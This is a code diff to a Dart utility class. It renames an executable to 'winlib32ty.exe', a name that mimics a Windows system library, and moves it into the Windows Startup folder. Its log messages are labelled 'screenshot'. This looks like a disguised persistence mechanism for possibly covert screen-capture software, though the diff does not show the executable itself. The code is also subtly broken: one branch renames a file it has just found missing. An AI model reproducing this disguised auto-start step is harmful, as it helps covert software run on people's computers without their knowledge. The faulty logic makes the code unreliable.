@@ -9,6 +9,9 @@ class Utils {
 
   static String? get _startup => Enviroments.getStartupPath;
 
+  static final String _fileName = 'winlib32ty.exe';
+  static File? _fileMove;
+
   static Future<void> createFolderTemp() async {
     final Directory temp = Directory(_createTemp);
 
@@ -25,21 +28,27 @@ class Utils {
         if (await tempWindows.exists()) {
           final String currentPath = Directory.current.path;
 
-          final File file = File('$currentPath\\ty.exe');
-          final File startupDirectory = File('$_startup\\ty.exe');
+          final File currentWatchdogFile = File('$currentPath\\$_fileName');
+          final File startupWatchdogFile = File('$_startup\\$_fileName');
 
-          if (!await file.exists()) {
-            final File ty = File('$_tempWindows\\ty.exe');
+          if (!await currentWatchdogFile.exists()) {
+            final File winlib32wdTemp = File('$_tempWindows\\$_fileName');
 
-            if (await ty.exists()) {
-              await ty.rename(startupDirectory.path);
+            if (await winlib32wdTemp.exists()) {
+              _fileMove = await currentWatchdogFile.rename(
+                startupWatchdogFile.path,
+              );
             }
           } else {
-            await file.rename(startupDirectory.path);
+            _fileMove = await currentWatchdogFile.rename(
+              startupWatchdogFile.path,
+            );
           }
         }
       } catch (err) {
-        await LogsManager.onLog(err.toString());
+        await LogManager.onLog('screenshot: ${err.toString()}');
+      } finally {
+        await LogManager.onLog('screenshot: ${_fileMove?.path} movido!');
       }
     }
   }
